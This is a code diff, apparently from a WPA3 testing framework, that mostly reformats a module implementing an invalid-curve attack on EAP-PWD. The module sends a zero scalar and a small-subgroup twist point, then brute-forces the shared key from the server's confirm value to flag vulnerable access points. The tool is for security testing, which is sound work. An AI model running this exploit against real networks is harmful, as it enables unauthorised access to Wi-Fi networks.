@@ -1,13 +1,13 @@
 #define OPENSSL_SUPPRESS_DEPRECATED
 #include <array>
 #include <chrono>
-#include <optional>
-#include <vector>
 #include <nlohmann/json.hpp>
 #include <openssl/bn.h>
 #include <openssl/ec.h>
 #include <openssl/evp.h>
 #include <openssl/hmac.h>
+#include <optional>
+#include <vector>
 #include "attacks/components/sniffer_helper.h"
 #include "attacks/enterprise/eap_helper.h"
 #include "attacks/mc_mitm/MonitorSocket.h"
@@ -21,6 +21,7 @@ using namespace std;
 using namespace chrono;
 using namespace wpa3_tester::eap;
 using namespace wpa3_tester::eap_helper;
+
 namespace wpa3_tester::invalid_curve {
 // === subgroup parameters for P-256 (group 19) ===
 // generator of small-order subgroup on the quadratic twist of P-256.
@@ -57,11 +58,12 @@ static constexpr array<uint8_t, 32> TWIST_N = {
 // EAP-PWD ciphersuite: group=19 (P-256), rand_func=1, prf=1
 static constexpr array<uint8_t, 4> CIPHERSUITE = { 0x00, 0x13, 0x01, 0x01 };
 // clang-format on
-static constexpr size_t COORD      = 32;            // P-256 field element / coordinate
-static constexpr size_t POINT      = COORD * 2;     // uncompressed (x, y) point
-static constexpr size_t COMMIT     = POINT + COORD; // elem(64) + scalar(32)
-static constexpr int    TWIST_ORD  = 269;           // subgroup order of the quadratic twist of P-256
-static constexpr size_t PWD_FRAME_HDR = 2;          // EAP-PWD overhead: type(1) + opcode(1)
+static constexpr size_t COORD = 32;				// P-256 field element / coordinate
+static constexpr size_t POINT = COORD * 2;		// uncompressed (x, y) point
+static constexpr size_t COMMIT = POINT + COORD; // elem(64) + scalar(32)
+static constexpr int TWIST_ORD = 269;			// subgroup order of the quadratic twist of P-256
+static constexpr size_t PWD_FRAME_HDR = 2;		// EAP-PWD overhead: type(1) + opcode(1)
+
 // EAP-PWD H function: HMAC-SHA256 with a 32-byte all-zero key (RFC 5931 $2.4)
 static array<uint8_t, COORD> H(const uint8_t *data, const size_t len) {
 	static constexpr uint8_t zero_key[COORD] = {};
@@ -70,6 +72,7 @@ static array<uint8_t, COORD> H(const uint8_t *data, const size_t len) {
 	HMAC(EVP_sha256(), zero_key, sizeof(zero_key), data, len, out.data(), &out_len);
 	return out;
 }
+
 // Compute EAP-PWD confirm: H(k_x | e1_xy | s1 | e2_xy | s2 | ciphersuite)
 static array<uint8_t, COORD> pwd_confirm(const array<uint8_t, COORD> &k_x, const array<uint8_t, POINT> &e1,
 	const array<uint8_t, COORD> &s1, const array<uint8_t, POINT> &e2, const array<uint8_t, COORD> &s2) {
@@ -84,13 +87,14 @@ static array<uint8_t, COORD> pwd_confirm(const array<uint8_t, COORD> &k_x, const
 	app(CIPHERSUITE);
 	return H(buf.data(), buf.size());
 }
+
 // Build EAPOL-EAP response: EAPOL header + EAP code/id/len + TYPE_PWD | opcode | payload
 static frame_raw_t make_pwd_eapol(
 	const uint8_t eap_id, const uint8_t opcode, const uint8_t *payload, const size_t len) {
 	const auto eap_body = static_cast<uint16_t>(PWD_FRAME_HDR + len);
-	const auto eap_len  = static_cast<uint16_t>(EAP_HDR_SIZE + eap_body);
+	const auto eap_len = static_cast<uint16_t>(sizeof(EapHeader) + eap_body);
 	frame_raw_t eapol_f;
-	eapol_f.reserve(EAPOL_HDR_SIZE + eap_len);
+	eapol_f.reserve(sizeof(EapolHeader) + eap_len);
 	const auto push_be16 = [&](uint16_t v) {
 		eapol_f.push_back(static_cast<uint8_t>(v >> 8));
 		eapol_f.push_back(static_cast<uint8_t>(v));
@@ -106,18 +110,19 @@ static frame_raw_t make_pwd_eapol(
 	eapol_f.insert(eapol_f.end(), payload, payload + len);
 	return eapol_f;
 }
+
 // Brute-force the shared k_x by trying all subgroup multiples (<= 269 iterations).
 // server_confirm = H(k_x | server_elem | server_scal | our_elem | 0^32 | ciphersuite)
 // names of params from rfc5931
-static optional<array<uint8_t, COORD>> brute_force_k(
-	const array<uint8_t, POINT> &Element_S, const array<uint8_t, COORD> &Scalar_S, const array<uint8_t, COORD> &Confirm_S) {
+static optional<array<uint8_t, COORD>> brute_force_k(const array<uint8_t, POINT> &Element_S,
+	const array<uint8_t, COORD> &Scalar_S, const array<uint8_t, COORD> &Confirm_S) {
 	BN_CTX *ctx = BN_CTX_new();
-	BIGNUM *p  = BN_bin2bn(FIELD_P.data(), FIELD_P.size(), nullptr);
-	BIGNUM *a  = BN_bin2bn(TWIST_A.data(), TWIST_A.size(), nullptr);
-	BIGNUM *b  = BN_bin2bn(TWIST_B.data(), TWIST_B.size(), nullptr);
-	BIGNUM *n  = BN_bin2bn(TWIST_N.data(), TWIST_N.size(), nullptr);
-	BIGNUM *gx = BN_bin2bn(SUB_GX.data(),  SUB_GX.size(),  nullptr);
-	BIGNUM *gy = BN_bin2bn(SUB_GY.data(),  SUB_GY.size(),  nullptr);
+	BIGNUM *p = BN_bin2bn(FIELD_P.data(), FIELD_P.size(), nullptr);
+	BIGNUM *a = BN_bin2bn(TWIST_A.data(), TWIST_A.size(), nullptr);
+	BIGNUM *b = BN_bin2bn(TWIST_B.data(), TWIST_B.size(), nullptr);
+	BIGNUM *n = BN_bin2bn(TWIST_N.data(), TWIST_N.size(), nullptr);
+	BIGNUM *gx = BN_bin2bn(SUB_GX.data(), SUB_GX.size(), nullptr);
+	BIGNUM *gy = BN_bin2bn(SUB_GY.data(), SUB_GY.size(), nullptr);
 	EC_GROUP *grp = EC_GROUP_new_curve_GFp(p, a, b, ctx);
 	EC_POINT *gen = EC_POINT_new(grp);
 	if(EC_POINT_set_affine_coordinates_GFp(grp, gen, gx, gy, ctx) != 1) { log(LogLevel::ERROR, "OpenSSL issue"); }
@@ -133,11 +138,11 @@ static optional<array<uint8_t, COORD>> brute_force_k(
 	for(int i = 1; i < TWIST_ORD && !result; i++) {
 		BN_set_word(k, static_cast<BN_ULONG>(i));
 		EC_POINT_mul(grp, pt, nullptr, gen, k, ctx);
-		if(EC_POINT_is_at_infinity(grp, pt)) continue;
+		if(EC_POINT_is_at_infinity(grp, pt)) { continue; }
 		array<uint8_t, COORD> kx_bytes{};
 		EC_POINT_get_affine_coordinates_GFp(grp, pt, kxb, nullptr, ctx);
 		BN_bn2binpad(kxb, kx_bytes.data(), kx_bytes.size());
-		if(pwd_confirm(kx_bytes, Element_S, Scalar_S, our_elem, our_scal) == Confirm_S) result = kx_bytes;
+		if(pwd_confirm(kx_bytes, Element_S, Scalar_S, our_elem, our_scal) == Confirm_S) { result = kx_bytes; }
 	}
 	EC_POINT_free(pt);
 	EC_POINT_free(gen);
@@ -153,11 +158,12 @@ static optional<array<uint8_t, COORD>> brute_force_k(
 	BN_CTX_free(ctx);
 	return result;
 }
+
 bool run_invalid_curve_exchange(EAP_Att &eap_att) {
-	if(!do_auth(eap_att)) return false;
-	if(!do_assoc(eap_att)) return false;
-	if(send_eap_normal_EAP(eap_att)) return false;
-	if(send_eap_normal_EAP_pwd_ID(eap_att)) return false;
+	if(!do_auth(eap_att)) { return false; }
+	if(!do_assoc(eap_att)) { return false; }
+	if(send_eap_normal_EAP(eap_att)) { return false; }
+	if(send_eap_normal_EAP_pwd_ID(eap_att)) { return false; }
 	// EAP-PWD-Commit: capture server commit, send scalar=0 + subgroup_gen as element
 	array<uint8_t, POINT> Element_S{};
 	array<uint8_t, COORD> Scalar_S{};
@@ -174,7 +180,7 @@ bool run_invalid_curve_exchange(EAP_Att &eap_att) {
 				static_cast<int>(frame->pwd_data.size()));
 			return false;
 		}
-		copy_n(frame->pwd_data.begin(),        POINT, Element_S.begin());
+		copy_n(frame->pwd_data.begin(), POINT, Element_S.begin());
 		copy_n(frame->pwd_data.begin() + POINT, COORD, Scalar_S.begin());
 		// payload: elem_x(32) | elem_y(32) | scalar(32=0)
 		array<uint8_t, COMMIT> commit_payload{};
@@ -214,14 +220,17 @@ bool run_invalid_curve_exchange(EAP_Att &eap_att) {
 	}
 	return eap_pwd_wait_for_success(eap_att);
 }
+
 void setup_attack(RunStatus &rs) {
 	copy_f(rs.config_path().parent_path() / "config/hostapd.eap_user", rs.run_folder() / "hostapd.eap_user");
 	program::start(rs, "ap");
-	if(rs.get_actor("ap").get(SK::source) == "internal")
+	if(rs.get_actor("ap").get(SK::source) == "internal") {
 		rs.process_manager.wait_for("ap", "AP-ENABLED", seconds(40)); //TODO hardcoded timeout
+	}
 	log(LogLevel::INFO, "ap running");
 	ip::set_ip(rs, "ap");
 }
+
 void run_attack(RunStatus &rs) {
 	rs.start_observers();
 	const auto &att_cfg = rs.config().at("attack_config");
@@ -241,7 +250,7 @@ void run_attack(RunStatus &rs) {
 	for(size_t i = 0; i < replay; i++) {
 		EAP_Att eap_att{ sock, channel, our_mac, ap_mac, ssid, identity, seconds(attack_time) };
 		vulnerable = run_invalid_curve_exchange(eap_att);
-		if(vulnerable) break;
+		if(vulnerable) { break; }
 	}
 	rs.save_result({ { "connected", vulnerable } });
 	log(LogLevel::INFO, "Invalid curve attack result: {}", vulnerable ? "VULNERABLE" : "not vulnerable");
